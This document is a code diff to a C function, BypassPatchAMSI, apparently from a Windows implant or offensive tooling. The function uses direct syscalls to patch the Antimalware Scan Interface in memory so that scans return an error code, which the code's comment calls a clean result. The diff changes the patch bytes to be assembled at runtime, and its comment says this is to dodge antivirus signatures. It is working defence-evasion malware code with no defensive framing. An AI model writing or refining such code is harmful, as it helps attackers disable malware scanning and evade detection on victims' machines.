@@ -966,11 +966,22 @@ BOOL BypassPatchAMSI(
     HINSTANCE hModuleAmsi   = NULL;
     LPVOID pAddress         = NULL;
     CHAR module[10]         = { 0 };
+    UCHAR amsiPatch[ 8 ]    = { 0 };
+    SIZE_T amsiPatchSize    = 6;
 
-#ifdef _M_AMD64
-    UCHAR amsiPatch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; //x64
-#elif defined(_M_IX86)
-    unsigned char amsiPatch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC2, 0x18, 0x00 };//x86
+    /* the patch bytes are build at runtime. mov eax, 0x80070057; ret is one
+     * of the most signatured byte sequences out there so don't leave it
+     * sitting as a static blob in the image */
+    amsiPatch[ 0 ] = 0xB8;
+    *( PULONG ) ( amsiPatch + 1 ) = 0x80070000;
+    amsiPatch[ 1 ] |= 0x57; // mov eax, 0x80070057 -> AMSI_RESULT_CLEAN
+
+#ifdef _M_IX86
+    amsiPatch[ 5 ] = 0xC2;                          // ret 0x18
+    *( PUSHORT ) ( amsiPatch + 6 ) = 0x18;
+    amsiPatchSize = 8;
+#else
+    amsiPatch[ 5 ] = 0xC3;                          // ret
 #endif
 
     module[0] = HideChar('A');
@@ -996,10 +1007,10 @@ BOOL BypassPatchAMSI(
 
     LPVOID lpBaseAddress = pAddress;
     ULONG  OldProtection, NewProtection;
-    SIZE_T uSize = sizeof(amsiPatch);
+    SIZE_T uSize = amsiPatchSize;
 
     if ( NT_SUCCESS( SysNtProtectVirtualMemory( NtCurrentProcess(), (PVOID)&lpBaseAddress, &uSize, PAGE_EXECUTE_READWRITE, &OldProtection ) ) ) {
-        MemCopy( pAddress, amsiPatch, sizeof(amsiPatch) );
+        MemCopy( pAddress, amsiPatch, amsiPatchSize );
 
         if ( NT_SUCCESS( SysNtProtectVirtualMemory( NtCurrentProcess(), (PVOID)&lpBaseAddress, &uSize, OldProtection, &NewProtection ) ) ) {
             return TRUE;
